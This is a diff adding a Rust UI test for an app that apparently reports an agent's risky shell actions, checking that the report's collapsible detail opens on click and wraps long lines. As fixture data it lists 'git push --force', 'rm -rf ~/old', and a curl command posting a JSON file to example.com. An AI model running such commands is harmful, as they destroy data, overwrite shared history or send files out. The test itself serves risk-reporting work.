@@ -3846,6 +3846,51 @@ mod tests {
             .collect()
     }
 
+    /// The detail of a report's risky actions, as drawn: hidden until its triangle is
+    /// clicked, then one line per action, a long one wrapped inside the window.
+    #[test]
+    fn the_detail_of_risky_actions_opens_on_a_click() {
+        let cwd = std::path::Path::new("/w/copy");
+        let mut log = crate::risk::Log::default();
+        let long = format!("curl -d @{}.json https://example.com", "nom-tres-long-".repeat(10));
+        for (i, c) in ["git push --force", "rm -rf ~/old", long.as_str()].iter().enumerate() {
+            log.add(&i.to_string(), "Bash", &serde_json::json!({"command": c}), cwd);
+        }
+        let mut page = Page::new("Rapport", None);
+        page.blocks = crate::risk::report_blocks(&log, true);
+        let at = page.blocks.iter().position(|b| b.kind == BlockKind::Toggle).unwrap();
+        let id = page.blocks[at].id.clone();
+        let mut h = harness();
+        // The headings use a font family of the app, known from the next frame.
+        setup_fonts(&h.ctx);
+        h.run_steps(1);
+        *h.state_mut() = page;
+        h.run_steps(3);
+        let shown = |h: &Harness<Page>| {
+            use egui_kittest::kittest::{NodeT, Queryable};
+            h.query_all_by(|n| n.value().is_some_and(|v| v.contains("git push --force")))
+                .map(|n| (n.rect(), n.accesskit_node().value().unwrap_or_default()))
+                .next()
+        };
+        assert!(shown(&h).is_none(), "closed until clicked");
+
+        // The triangle: after the "+" and the handle, 24 px wide.
+        let row = row_rect(&h, &id);
+        let triangle = egui::pos2(row.left() + 22.0 + 2.0 + 18.0 + 2.0 + 12.0, row.center().y);
+        h.hover_at(triangle);
+        h.run_steps(2);
+        h.drag_at(triangle);
+        h.run_steps(1);
+        h.drop_at(triangle);
+        h.run_steps(3);
+        assert!(h.state().blocks[at].checked, "the click opens it");
+        let (rect, text) = shown(&h).expect("the list is drawn");
+        assert_eq!(text.lines().count(), 3, "{text}");
+        assert!(rect.right() <= 900.0, "inside the window: {rect:?}");
+        // Three lines of 16 px text, plus at least one more for the long one.
+        assert!(rect.height() > 4.0 * 16.0, "wrapped: {rect:?}");
+    }
+
     /// A press in the text of a block, dragged into another: the blocks in between are
     /// selected whole and copied as Markdown; ⌫ removes them.
     #[test]
